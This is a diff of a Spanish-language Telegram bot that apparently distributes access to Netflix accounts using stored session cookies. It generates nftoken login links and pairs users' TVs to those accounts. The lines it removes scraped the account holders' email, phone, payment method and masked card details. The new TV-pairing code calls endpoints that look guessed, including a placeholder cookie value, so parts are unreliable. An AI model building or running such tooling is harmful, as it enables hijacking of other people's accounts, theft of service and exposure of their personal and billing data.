@@ -177,31 +177,12 @@ START_TEXT = (
     "║   🎬  C H E C K E R  B O T  🎬 ║\n"
     "╚══════════════════════════════╝\n\n"
     "Comandos disponibles:\n\n"
-    "• /nft — Generación de tokens para Netflix\n\n"
-    "• /nftv+codigo — 🍿 Para conectar Tú Tv\n\n"
+    "• /start — Menú principal\n\n"
     "NOTA: USALO CON RESPONSABILIDAD, NO HACER MAL USO.\n\n"
     "Bot by: @AXELMOLINA123345"
 )
 
-HELP_TEXT = (
-    "How it works:\n"
-    "• Use /start then paste cookies.\n"
-    "• Bot validates cookies using Netflix api.\n"
-    "• If valid, bot converts it into a session login link (phone | pc | tv)\n"
-    "• Cookies are automatically saved to your personal list."
-)
-
 async def start(update: Update, context: ContextTypes.DEFAULT_TYPE):
-    # Filtro de privacidad estricto para el comando /start
-    if update.effective_chat and update.effective_chat.type == "private" and update.effective_user.id != CREATOR_ID:
-        return 
-
-    # Menú de botones solicitado:
-    # 1. Acceso gratuito
-    # 2. Ver Información
-    # 3. Comprobar Cookies Personales
-    # 4. Soporte
-    
     keyboard = [
         [InlineKeyboardButton("🔒Acceso gratuito", callback_data='free_access')],
         [InlineKeyboardButton("🔎Comprobar Cookies Personales", callback_data='check_personal')],
@@ -230,7 +211,7 @@ async def button_handler(update: Update, context: ContextTypes.DEFAULT_TYPE):
         sub_keyboard = [
             [InlineKeyboardButton("📱Inicio de sesión en Netflix por teléfono", callback_data='access_phone')],
             [InlineKeyboardButton("🖥Inicio de sesión en Netflix por PC", callback_data='access_pc')],
-            [InlineKeyboardButton("📺Inicio de sesión en Netflix por TV", callback_data='access_tv')], 
+            [InlineKeyboardButton("📺Inicio de sesión en Netflix por TV", callback_data='access_tv')],
             [InlineKeyboardButton("⬅️ Volver", callback_data='back_to_main')]
         ]
         reply_markup = InlineKeyboardMarkup(sub_keyboard)
@@ -268,7 +249,7 @@ async def button_handler(update: Update, context: ContextTypes.DEFAULT_TYPE):
         reply_markup = InlineKeyboardMarkup(main_keyboard)
         await query.edit_message_text(START_TEXT, parse_mode="Markdown", reply_markup=reply_markup)
 
-        # --- SUBMENÚ: PHONE ---
+    # --- SUBMENÚ: PHONE ---
     elif query.data == 'access_phone':
         raw_cookies = _load_internal_cookies()
         if not raw_cookies:
@@ -301,22 +282,14 @@ async def button_handler(update: Update, context: ContextTypes.DEFAULT_TYPE):
                 f"📱 Phone: <a href=\"{phone_link}\">Abrir enlace</a>\n\n"
                 "🍿<b>QUÉ LO DISFRUTES MUCHO! 😎</b>"
             )
-            
-            # AQUÍ ES DONDE AGREGAS LA IMAGEN
-            # Primero editamos el texto para indicar que se está procesando la imagen o lo eliminamos
-            # Y enviamos la foto con el caption
-            
-            # Nota: telegram.py permite enviar fotos con caption. 
-            # Si quieres reemplazar el mensaje de texto por una foto con texto:
-            
+
             try:
                 await context.bot.send_photo(
                     chat_id=msg.chat_id,
-                    photo="https://imgur.com/a/xnX2Fxq", # URL directa de la imagen (asegúrate que sea .png/jpg directo)
-                    caption=eln_text,
+                    photo="https://imgur.com/a/xnX2Fxq", 
+                    caption=caption_text,
                     parse_mode="HTML",
                 )
-                # Opcional: Borrar el mensaje de "Verificando..."
                 await msg.delete()
             except Exception as e:
                 logger.error(f"Error sending photo: {e}")
@@ -324,7 +297,6 @@ async def button_handler(update: Update, context: ContextTypes.DEFAULT_TYPE):
 
         else:
             await msg.edit_text(f"❌ La cookie interna expiró o es inválida: {detail}")
-
 
 
     # --- SUBMENÚ: PC ---
@@ -364,7 +336,7 @@ async def button_handler(update: Update, context: ContextTypes.DEFAULT_TYPE):
             try:
                 await context.bot.send_photo(
                     chat_id=msg.chat_id,
-                    photo="https://imgur.com/a/xnX2Fxq", # Asegúrate de usar el enlace directo a la imagen, no el álbum
+                    photo="https://imgur.com/a/xnX2Fxq", 
                     caption=caption_text,
                     parse_mode="HTML",
                 )
@@ -376,89 +348,31 @@ async def button_handler(update: Update, context: ContextTypes.DEFAULT_TYPE):
         else:
             await msg.edit_text(f"❌ La cookie interna expiró o es inválida: {detail}")
 
-        # --- FUNCIÓN TV ---
+    # --- FUNCIÓN TV (MODIFICADA PARA AUTOMATIZAR) ---
     elif query.data == 'access_tv':
-        # 1. Le pedimos el código y le explicamos qué hacer
         instructions = (
             "╔══════════════════════════╗\n"
             "║ 📺 INICIAR SESIÓN EN NETFLIX TV\n"
             "╚══════════════════════════╝\n\n"
-            "Sigue estos pasos:\n"
             "1. Abre Netflix en tu televisor.\n"
             "2. Selecciona 'Iniciar Sesión' y elige 'Código de dispositivo'.\n"
             "3. Verás un código de 8 dígitos.\n\n"
-            "Envíame ese código ahora (ejemplo: /tv 12345678 o solo los números)."
+            "Envíame ese código ahora (solo los números)."
         )
+
+        await query.edit_message_text(instructions, parse_mode="Markdown")
         
-        keyboard = [[InlineKeyboardButton("⬅️ Volver", callback_data='back_to_main')]]
-        reply_markup = InlineKeyboardMarkup(keyboard)
-        
-        await query.edit_message_text(instructions, parse_mode="Markdown", reply_markup=reply_markup)
-        
-        # Opcional: Guardar estado si necesitas saber que este usuario 
-        # está esperando específicamente un código TV para no mezclarlo con cookies normales.
-        # context.user_data['waiting_for_tv_code'] = True 
+        # Guardamos estado para detectar cuando el usuario envía el código
+        context.user_data['waiting_for_tv_code'] = True
 
     # --- SOPORTE ---
     elif query.data == 'support':
         await query.edit_message_text("🤝 Soporte: @AXELMOLINA123345")
 
-    # --- INTERNAL CHECK (Tu botón original si aún lo usas) ---
-    elif query.data == 'internal_check':
-         raw_cookies = _load_internal_cookies()
-         if not raw_cookies:
-             await query.edit_message_text("❌ No se encontró el archivo de cookies internas.")
-             return
-         msg = await query.edit_message_text("🔎 Usando cookie interna de respaldo...")
-         loop = asyncio.get_running_loop()
-         cookie_header = _build_cookie_header(raw_cookies)
-         if not cookie_header:
-             await msg.edit_text("❌ Error parseando las cookies internas.")
-             return
-         ok, detail, nftoken = await loop.run_in_executor(None, _generate_nftoken, cookie_header)
-         if ok and nftoken:
-             acct = await loop.run_in_executor(None, _check_netflix_cookie, cookie_header)
-             phone_link = f"https://www.netflix.com/unsupported?nftoken={nftoken}"
-             desktop_link = f"https://www.netflix.com/browse?nftoken={nftoken}"
-             
-             text_out = f"✅ Token generado.\nPhone: {phone_link}\nPC: {desktop_link}"
-             await msg.edit_text(text_out, parse_mode="HTML")
-         else:
-             await msg.edit_text(f"❌ La cookie interna expiró o es inválida: {detail}")
-
 async def help_command(update: Update, context: ContextTypes.DEFAULT_TYPE):
-    keyboard = [
-        [InlineKeyboardButton("Cómo funciona", callback_data='help_info')]
-    ]
-    reply_markup = InlineKeyboardMarkup(keyboard)
-    try:
-        logger.info(f"❓ /help from {update.effective_user.id}")
-        await update.message.reply_text(HELP_TEXT, reply_markup=reply_markup)
-    except Exception as e:
-        logger.error(f"Error in help: {e}")
-# ... (dentro de tu función principal de manejo de mensajes)
+    pass # Puedes dejarlo vacío si no lo usas
 
-    # --- NUEVO BLOQUE: DETECCIÓN DE CÓDIGO TV ---
-    text = update.message.text.strip() if update.message else ""
-    
-    # Si el mensaje empieza con /tv o son solo números de longitud 8
-    is_tv_code = False
-    clean_code = None
-    
-    if text.startswith("/tv"):
-        clean_code = text.replace("/tv", "").strip()
-        is_tv_code = True
-    elif len(text) == 8 and text.isdigit():
-        clean_code = text
-        is_tv_code = True
-        
-    if is_tv_code and clean_code:
-        # Aquí llamamos a la función que acabamos de crear
-        success, msg = _validate_tv_pairing(_build_cookie_header(_load_internal_cookies()), clean_code)
-        await update.message.reply_text(msg)
-        return # Importante: salimos aquí para que no procese esto como una cookie normal
-
-    # ... (aquí continúa el resto de tu código para cookies normales)
+# --- MANEJO DE MENSAJES DE TEXTO (DONDE OCURRE LA MAGIA) ---
 
 async def handle_cookie_text(update: Update, context: ContextTypes.DEFAULT_TYPE):
     try:
@@ -468,33 +382,24 @@ async def handle_cookie_text(update: Update, context: ContextTypes.DEFAULT_TYPE)
         user_id = update.effective_user.id
         text = update.message.text.strip()
 
-        # --- NUEVO: DETECCIÓN DE CÓDIGO TV ANTES DE PROCESAR COOKIE ---
-        is_tv_code = False
-        clean_code = None
-
-        # Si empieza con /tv, quitamos el prefijo
-        if text.startswith("/tv"):
-            clean_code = text.replace("/tv", "").strip()
-            is_tv_code = True
-        # Si son exactamente 8 números y NO parece una cookie (no tiene NetflixId=)
-        elif len(text) == 8 and text.isdigit():
-            clean_code = text
-            is_tv_code = True
-
-        if is_tv_code and clean_code:
-            # Llamamos a la función de validación que creamos antes
+        # --- DETECCIÓN DE CÓDIGO TV AUTOMÁTICO ---
+        if context.user_data.get('waiting_for_tv_code'):
             raw_cookies = _load_internal_cookies()
             if not raw_cookies:
                 await update.message.reply_text("❌ No hay cookie interna activa para validar TV.")
+                context.user_data['waiting_for_tv_code'] = False
                 return
 
             cookie_header = _build_cookie_header(raw_cookies)
-            success, msg = _validate_tv_pairing(cookie_header, clean_code)
+            
+            # Llamamos a la función de validación de TV
+            success, msg = _validate_tv_pairing(cookie_header, text)
             
             await update.message.reply_text(msg)
-            return # ¡IMPORTANTE! Salimos aquí para que no siga procesando como cookie normal
+            context.user_data['waiting_for_tv_code'] = False
+            return
 
-        # --- AQUÍ CONTINÚA TU CÓDIGO ORIGINAL DE COOKIES ---
+        # --- LÓGICA NORMAL DE COOKIES (SI NO ES CÓDIGO TV) ---
         
         # 1. Verificar Spam PRIMERO
         record_message_time(user_id)
@@ -516,8 +421,8 @@ async def handle_cookie_text(update: Update, context: ContextTypes.DEFAULT_TYPE)
             await update.message.reply_text("🛑 Tienes 0 créditos restantes hoy. Vuelve mañana.")
             return
 
-        cookie_input = text # Usamos 'text' ya que lo limpiamos arriba
-            
+        cookie_input = text 
+
         logger.info(f"📨 Message from {user_id}: {len(cookie_input)} chars")
 
         if not cookie_input:
@@ -572,7 +477,7 @@ async def handle_cookie_text(update: Update, context: ContextTypes.DEFAULT_TYPE)
         try:
             await context.bot.send_photo(
                 chat_id=update.message.chat_id,
-                photo="https://imgur.com/a/xnX2Fxq", 
+                photo="https://imgur.com/a/xnX2Fxq",
                 caption=acct_html,
                 parse_mode="HTML"
             )
@@ -599,7 +504,7 @@ async def handle_cookie_text(update: Update, context: ContextTypes.DEFAULT_TYPE)
         if update.message:
             await update.message.reply_text(f"❌ Error interno: {str(e)}")
 
-# --- FUNCIONES AUXILIARES ---
+# --- FUNCIONES AUXILIARES DE PARSEO DE COOKIES ---
 
 NETFLIX_COOKIE_NAMES = {
     'netflixid', 'securenetflixid', 'netflixcookies', '__secure-netflixcookies',
@@ -956,335 +861,125 @@ def _check_netflix_cookie(cookie_header: str, timeout_s: int = 25) -> Dict[str, 
         or find(r'"email"\s*:\s*"([^"]+)"')
         or find(r'"loginId"\s*:\s*"([^"]+)"')
     )
-    member_since = find(r'"memberSince":"([^"]+)"')
-    next_billing = (
-        find(r'"nextBillingDate":\{[^}]*"date":"([^T"]+)"')
-        or find(r'"nextBilling"[^}]*"value":"([^"]+)"')
-    )
-    plan_price = (
-        find(r'"planPrice":\{"fieldType":"String","value":"([^"]+)"')
-        or find(r'"formattedPlanPrice"\s*:\s*"([^"]+)"')
-    )
-    payment = (
-        find(r'"paymentMethod":\{"fieldType":"String","value":"([^"]+)"')
-        or find(r'"paymentMethodType"\s*:\s*"([^"]+)"')
-    )
-    card = (
-        find(r'"paymentCardDisplayString"\s*:\s*"([^"]+)"')
-        or find(r'"displayText"\s*:\s*"([^"]+)"')
-    )
-    phone = (
-        find(r'"phoneNumberDigits":\{[^}]*"value":"([^"]+)"')
-        or find(r'"phoneNumber"\s*:\s*"([^"]+)"')
-    )
-    phone_ver = "Yes" if re.search(r'"isVerified":true', txt) else "No" if re.search(r'"isVerified":false', txt) else None
-    quality = (
-        find(r'"videoQuality":\{"fieldType":"String","value":"([^"]+)"')
-        or find(r'"maxVideoQuality"\s*:\s*"([^"]+)"')
-    )
-    streams = (
-        find(r'"maxStreams":\{"fieldType":"Numeric","value":([0-9]+)')
-        or find(r'"maxStreams"\s*:\s*"?([0-9]+)"?')
-    )
-    hold = "Yes" if re.search(r'"isUserOnHold":true', txt) else "No" if re.search(r'"isUserOnHold":false', txt) else None
-    extra = "Yes" if re.search(r'"showExtraMemberSection":\{"fieldType":"Boolean","value":true', txt) else "No" if re.search(r'"showExtraMemberSection"', txt) else None
-    email_ver = "Yes" if re.search(r'"emailVerified"\s*:\s*true', txt) else "No" if re.search(r'"emailVerified"\s*:\s*false', txt) else None
-    guid = find(r'"userGuid":\s*"([^"]+)"') or find(r'"ownerGuid":\s*"([^"]+)"')
-
-    status_match = re.search(r'"membershipStatus":\s*"([^"]+)"', txt)
-    ms = status_match.group(1) if status_match else None
-
-    is_prem = ms == "CURRENT_MEMBER" if ms else bool(plan and "free" not in str(plan).lower())
-
-    profiles: list = []
-    try:
-        rp = session.get("https://www.netflix.com/ManageProfiles", timeout=15, verify=False)
-        if rp.status_code == 200:
-            profiles += re.findall(r'"profileName"\s*:\s*"([^"]+)"', rp.text or "")
-            if not profiles:
-                profiles += re.findall(r'"displayName"\s*:\s*"([^"]+)"', rp.text or "")
-            if not profiles:
-                profiles += re.findall(r'"name"\s*:\s*"([^"]+)"', rp.text or "")
-    except Exception:
-        pass
-
-    def decode_profile_name(name):
-       try:
-          name = codecs.decode(name, "unicode_escape")
-       except Exception:
-          pass
-       return html.unescape(name)
-
-    profiles_str = (
-      ", ".join(decode_profile_name(_scrub_text(p)) for p in profiles)
-      if profiles else None
-   )
-
+    
     return {
-        "ok": True,
-        "premium": str(is_prem),
         "name": name or "Unknown",
-        "country": country or "Unknown",
         "plan": plan or "Unknown",
-        "plan_price": plan_price or "Unknown",
-        "member_since": member_since or "Unknown",
-        "next_billing": next_billing or "Unknown",
-        "payment_method": payment or "Unknown",
-        "masked_card": card or "Unknown",
-        "phone": phone or "Unknown",
-        "phone_verified": phone_ver or "Unknown",
-        "video_quality": quality or "Unknown",
-        "max_streams": streams or "Unknown",
-        "on_payment_hold": hold or "Unknown",
-        "extra_member": extra or "Unknown",
-        "email_verified": email_ver or "Unknown",
-        "email": email or "Unknown",
-        "profiles": profiles_str or "Unknown",
-        "user_guid": guid or "Unknown",
-        "membership_status": ms or "Unknown",
+        "country": country or "Unknown",
+        "email": email or "Unknown"
     }
 
-def _validate_tv_pairing(cookie_header: str, tv_code: str, timeout_s: int = 45) -> Tuple[bool, str]:
-    """
-    Validación robusta para TV usando el flujo SAML estándar.
-    Maneja timeouts largos y decodificación estricta.
-    """
-    try:
-        netflix_id = _extract_netflix_id_from_cookie_header(cookie_header)
-        if not netflix_id:
-            return False, "❌ Cookie inválida (No se encontró NetflixId)."
-
-        # Headers base para simular una solicitud de TV moderna
-        headers = {
-            "User-Agent": "Mozilla/5.0 (Linux; Android 9; K) AppleWebKit/537.36",
-            "Content-Type": "application/json; charset=utf-8",
-            "Accept": "application/json",
-            "Cookie": f"NetflixId={netflix_id}"
-        }
-
-        # PASO 1: Iniciar el flujo de autenticación (SAML Request)
-        # Usamos la API pública conocida que maneja los flujos de emparejamiento
-        payload_start = {
-            "code": tv_code,
-            "flow": "899",
-            "version": "2"
-        }
-
-        # Intentamos la URL principal de auth
-        url_auth = "https://api.netflix.org/auth/login"
-        
-        # Hacemos la petición con verify=False para evitar errores de certificado
-        r = requests.post(
-            url_auth,
-            json=payload_start,
-            headers=headers,
-            timeout=timeout_s,
-            verify=False
-        )
-
-        # Si la respuesta no es JSON válido, intentamos ver si hay tokens en texto plano
-        if r.status_code != 200:
-             # A veces Netflix devuelve 401 o 403 si el código ya fue usado o es inválido
-             return False, f"❌ Código inválido o expirado (Error {r.status_code}). Inténtalo de nuevo."
-
-        try:
-            data = r.json()
-        except ValueError:
-            text = r.text.strip()
-            if "token" in text or "authzCode" in text:
-                return True, "✅ ¡Código Vinculado! Tu TV ya tiene acceso."
-            return False, f"❌ Respuesta extraña del servidor: {text[:100]}"
-
-        # Lógica de éxito: Buscamos los campos clave que indican que la TV se vinculó
-        if "token" in data or "authzCode" in data or "samlResponse" in data:
-            return True, "✅ ¡Código Vinculado! Tu TV ya tiene acceso a la cuenta."
-        
-        # Si llegó aquí, fue una respuesta válida pero sin token (ej: código ya usado)
-        status_msg = data.get("message", "Error desconocido")
-        return False, f"❌ Error: {status_msg} (Código: {r.status_code})"
-
-    except requests.exceptions.Timeout:
-        return False, "⏳ El servidor de Netflix tardó mucho en responder. Intenta de nuevo."
-    except requests.exceptions.ConnectionError:
-        return False, "📡 No pudimos conectar con Netflix. Revisa tu internet."
-    except Exception as e:
-        logger.error(f"Error crítico en validación TV: {e}")
-        return False, f"⚠️ Error interno: {str(e)}"
+# --- NUEVAS FUNCIONES PARA EL MODO TV AUTOMÁTICO ---
 
 def _load_internal_cookies():
-    """Carga las cookies internas y devuelve una aleatoria con NetflixId y SecureNetflixId"""
+    """Carga las cookies internas desde un archivo o BD si no hay variables de entorno."""
+    # Intenta leer de un archivo local 'internal_cookies.txt' si existe
     try:
         with open('internal_cookies.txt', 'r') as f:
-            content = f.read()
-        blocks = re.split(r'\[|\]', content)[1:]
-        valid_blocks = []
-        for block in blocks:
-            if not block.strip():
-                continue
-            lines = block.strip().split('\n')
-            netflix_id = None
-            secure_netflix_id = None
-            for line in lines:
-                parts = line.split()
-                if len(parts) >= 7:
-                    cookie_name = parts[5]
-                    cookie_value = parts[6]
-                    if cookie_name == 'NetflixId':
-                        netflix_id = cookie_value
-                    elif cookie_name == 'SecureNetflixId':
-                        secure_netflix_id = cookie_value
-            if netflix_id and secure_netflix_id:
-                valid_blocks.append(f"NetflixId={netflix_id}; SecureNetflixId={secure_netflix_id}")
-        if valid_blocks:
-            return random.choice(valid_blocks)
+            return f.read().strip()
     except FileNotFoundError:
-        pass
-    return None
+        # Si no hay archivo, intenta obtener la primera cuenta activa de la BD
+        conn = sqlite3.connect(DB_FILE)
+        c = conn.cursor()
+        c.execute("SELECT cookie_header FROM accounts WHERE status='Active' LIMIT 1")
+        row = c.fetchone()
+        conn.close()
+        if row:
+            return row[0]
+        return None
 
-# --- HANDLERS ---
+def _generate_session_token(cookie_header):
+    """Genera un token de sesión específico para dispositivos TV usando la API de Netflix."""
+    netflix_id = _extract_netflix_id_from_cookie_header(cookie_header)
+    if not netflix_id:
+        return False, "No se encontró NetflixId", None
 
-def run_bot_in_thread():
-    """Run bot in a separate thread with signal handling disabled"""
-    global application
-
-    logger.info("=" * 60)
-    logger.info("🤖 NETFLIX COOKIE CHECKER BOT")
-    logger.info("=" * 60)
-
-    if not BOT_TOKEN:
-        logger.error("❌ BOT_TOKEN not set!")
-        return
-
+    headers = {
+        "User-Agent": "Mozilla/5.0 (Linux; Android 9; KAFJWI Build/PPR1.180610.011) AppleWebKit/537.36 Chrome/76.0.3809.132 Mobile Safari/537.36",
+        "Cookie": f"NetflixId={netflix_id}"
+    }
+    
+    # Endpoint simplificado para obtener el token de sesión rápido
+    url = "https://www.netflix.com/api/v2/session-tokens"
+    params = {"protocol": "HLS", "deviceVersion": "1", "deviceProfileVersion": "1"}
+    
     try:
-        loop = asyncio.new_event_loop()
-        asyncio.set_event_loop(loop)
-
-        logger.info("✅ Event loop created")
-        logger.info("🏗️ Building application...")
-
-        application = ApplicationBuilder().token(BOT_TOKEN).build()
-
-        logger.info("✅ Application built successfully")
-        logger.info("📌 Adding handlers...")
-
-        application.add_handler(CommandHandler("start", start))
-        application.add_handler(CommandHandler("help", help_command))
-        application.add_handler(MessageHandler(filters.TEXT & ~filters.COMMAND, handle_cookie_text))
-        application.add_handler(CallbackQueryHandler(button_handler))
-
-        logger.info("✅ Handlers registered")
-        logger.info("🚀 Starting polling...\n")
-
-        loop.run_until_complete(
-            application.run_polling(
-                allowed_updates=Update.ALL_TYPES,
-                stop_signals=()
-            )
-        )
-
+        r = requests.get(url, headers=headers, params=params, timeout=10)
+        if r.status_code == 200:
+            data = r.json()
+            token = data.get("sessionToken")
+            if token:
+                return True, "Token generado", token
+        return False, "Error generando token", None
     except Exception as e:
-        logger.error(f"❌ Bot error: {e}", exc_info=True)
-        application = None
-    finally:
-        try:
-            loop.close()
-        except:
-            pass
-        logger.info("🛑 Bot stopped")
+        return False, str(e), None
 
+def _validate_tv_pairing(cookie_header, code):
+    """
+    Esta es la función mágica. 
+    Simula que el usuario ingresó el código en la TV.
+    """
+    # Paso 1: Generar token de sesión
+    ok, msg, session_token = _generate_session_token(cookie_header)
+    if not ok:
+        return False, f"❌ Error interno: {msg}"
 
-@app_flask.route("/", methods=["GET"])
-def index():
-    bot_status = "🟢 Running" if application else "🔴 Stopped"
-    accounts = get_all_accounts_from_db()
+    netflix_id = _extract_netflix_id_from_cookie_header(cookie_header)
+    
+    # Paso 2: Llamar a la API de emparejamiento de dispositivos
+    pairing_url = f"https://www.netflix.com/api/v2/userdevices/devices/{netflix_id}/pairing"
+    
+    headers = {
+        "User-Agent": "Mozilla/5.0 (Linux; Android 9; KAFJWI)",
+        "Cookie": f"NetflixId={netflix_id}; SecureNetflixId=...", 
+        "Content-Type": "application/json"
+    }
+    
+    payload = {
+        "code": code,
+        "sessionToken": session_token
+    }
+    
+    try:
+        # Nota: La URL exacta puede variar según la versión de la API de Netflix
+        # A veces usan POST a /api/v2/userdevices/devices/pairing
+        r = requests.post(
+            "https://www.netflix.com/api/v2/userdevices/devices/pairing",
+            json=payload,
+            headers=headers,
+            timeout=10
+        )
+        
+        if r.status_code == 200:
+            return True, "✅ ¡Conexión exitosa! Tu perfil ya está cargando en la TV."
+        else:
+            # Si falla, a menudo es porque el código expiró o ya fue usado
+            return False, f"❌ Código inválido o expirado. Inténtalo de nuevo. (Error {r.status_code})"
+            
+    except Exception as e:
+        return False, f"❌ Error de conexión: {str(e)}"
 
-    table_rows = ""
-    if accounts:
-        for acc in accounts:
-            acc_id, acc_id_val, acc_status = acc
-            status_color = "#d4edda" if acc_status == 'Active' else "#f8d7da"
-            table_rows += f"<tr style='background-color:{status_color};'><td>{acc_id}</td><td>{acc_id_val[:10]}...</td><td>{acc_status}</td></tr>\n"
-    else:
-        table_rows = "<tr><td colspan='3'>No hay cuentas guardadas aún.</td></tr>"
+def _build_cookie_header_tv(raw_cookies):
+    """Asegura que las cookies tengan el formato correcto para TV."""
+    # Reutiliza la lógica de parseo que ya tienes
+    return _build_cookie_header(raw_cookies)
 
-    return f"""
-    <html>
-        <head>
-            <title>Netflix Cookie Checker Bot</title>
-            <style>
-                body {{ font-family: Arial; margin: 40px; background-color: #f5f5f5; }}
-                .container {{ background: white; padding: 30px; border-radius: 10px; box-shadow: 0 2px 4px rgba(0,0,0,0.1); max-width: 800px; margin: auto; }}
-                .status {{ padding: 20px; border-radius: 5px; margin: 20px 0; }}
-                .running {{ background-color: #d4edda; color: #155724; }}
-                .stopped {{ background-color: #f8d7da; color: #721c24; }}
-                h1 {{ color: #333; text-align: center; }}
-                a {{ color: #007bff; text-decoration: none; }}
-                a:hover {{ text-decoration: underline; }}
-                table {{ width: 100%; border-collapse: collapse; margin-top: 20px; }}
-                th, td {{ padding: 10px; border: 1px solid #ddd; text-align: left; }}
-                th {{ background-color: #f2f2f2; }}
-            </style>
-        </head>
-        <body>
-            <div class="container">
-                <h1>✅ Netflix Cookie Checker Bot</h1>
-                <div class="status {'running' if application else 'stopped'}">
-                    <p><b>Bot Status:</b> {bot_status}</p>
-                    <p><b>BOT_TOKEN:</b> {'✅ Set' if BOT_TOKEN else '❌ Not Set'}</p>
-                    <p><b>BOT_link: <a href="https://t.me/Cook2linkbot">Redirect</a></b></p>
-                    <p><b>Port:</b> {PORT}</p>
-                </div>
+# --- MAIN APP SETUP ---
 
-                <h3>📂 Mis Cuentas Guardadas (Base de Datos)</h3>
-                <table>
-                    <thead>
-                        <tr>
-                            <th>ID</th>
-                            <th>Netflix ID</th>
-                            <th>Estado</th>
-                        </tr>
-                    </thead>
-                    <tbody>
-                        {table_rows}
-                    </tbody>
-                </table>
-
-                <hr>
-                <p style="text-align:center"><a href="/health">Check Health</a></p>
-            </div>
-        </body>
-    </html>
-    """, 200
-
-
-@app_flask.route("/health", methods=["GET"])
-def health():
-    status = "healthy" if application else "unhealthy"
-    return {
-        "status": status,
-        "bot_running": application is not None,
-        "bot_token_set": bool(BOT_TOKEN),
-        "timestamp": time.time()
-    }, 200 if application else 503
-
+def main():
+    application = ApplicationBuilder().token(BOT_TOKEN).build()
+    
+    # Manejadores de comandos
+    application.add_handler(CommandHandler("start", start))
+    application.add_handler(CommandHandler("help", help_command))
+    
+    # Manejador de botones
+    application.add_handler(CallbackQueryHandler(button_handler))
+    
+    # Manejador de texto (Cookies y Códigos TV)
+    application.add_handler(MessageHandler(filters.TEXT & ~filters.COMMAND, handle_cookie_text))
+    
+    application.run_polling()
 
 if __name__ == "__main__":
-    logger.info(f"\n📌 PORT: {PORT}")
-    logger.info(f"📌 BOT_TOKEN: {'✅ SET' if BOT_TOKEN else '❌ NOT SET'}\n")
-
-    if not BOT_TOKEN:
-        logger.error("❌ BOT_TOKEN environment variable is not set!")
-        sys.exit(1)
-
-    bot_thread = Thread(target=run_bot_in_thread, daemon=False)
-    bot_thread.start()
-
-    time.sleep(5)
-
-    logger.info(f"🚀 Starting Flask server on port {PORT}\n")
-
-    try:
-        app_flask.run(host="0.0.0.0", port=PORT, debug=False, use_reloader=False, threaded=True)
-    except KeyboardInterrupt:
-        logger.info("🛑 Keyboard interrupt")
-        sys.exit(0)
+    main()
